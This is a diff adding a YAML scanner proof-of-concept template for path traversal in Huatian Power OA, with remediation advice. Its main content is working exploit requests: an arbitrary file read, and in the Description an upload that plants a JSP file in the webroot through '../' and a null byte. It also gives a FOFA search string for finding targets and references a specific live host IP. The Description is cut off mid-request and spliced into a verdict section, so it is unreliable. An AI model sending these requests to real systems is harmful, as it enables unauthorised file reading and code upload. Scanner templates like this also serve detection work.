@@ -1,0 +1,88 @@
+Id:
+VulnIde: 'vuln-Tss-0518-2'
+Name: '华天动力OA漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/OAapp/jsp/trace/ntkodownload.jsp?filename=../../../../../../../htoa/Tomcat/webapps/OAapp/jsp/trace/ntkodownload.jsp'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】华天动力OA漏洞
+
+  fofa
+
+  app="华天动力-OA8000"
+
+  华天动力OA_htpage-readfile任意文件读取漏洞
+
+  GET /OAapp/jsp/trace/ntkodownload.jsp?filename=../../../../../../../htoa/Tomcat/webapps/OAapp/jsp/trace/ntkodownload.jsp HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:105.0) Gecko/20100101 Firefox/105.0
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+
+  htpage-MyHttpServlet-upload
+
+  POST /OAapp/MyHttpServlet?username=admin HTTP/1.1
+  Host: 
+  User-Agent: python-requests/2.31.0
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+  Content-Type: multipart/form-data; boundary=--------------------------533212604817836013445627
+  Content-Length: 233
+
+  ----------------------------533212604817836013445627
+  Content-Disposition: form-data; name="file";filename="../../../../../../webapps/ROOT/qypzfeaz.jsp%00.jpg
+
+  qypzfeaz19689315
+  ----------------------------533212604817836013445627--
+
+  文件路径
+
+  GET /qypzfeaz.jsp;.html HTTP/1.1
+  Host: 
+  User-Agent: python-requests/2.31.0
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+
+  htpages_upload
+
+  一、获取path,获取不到默认取D:/htoa/
+  POST /OAapp/jsp/upload.jsp HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:103.0) Gecko/20100101 Firef
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-8325）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://116.63.142.107:8081/OAapp/jsp/upload.jsp'
+PocType: yaml
+PocNum: 1
+Hash: ""
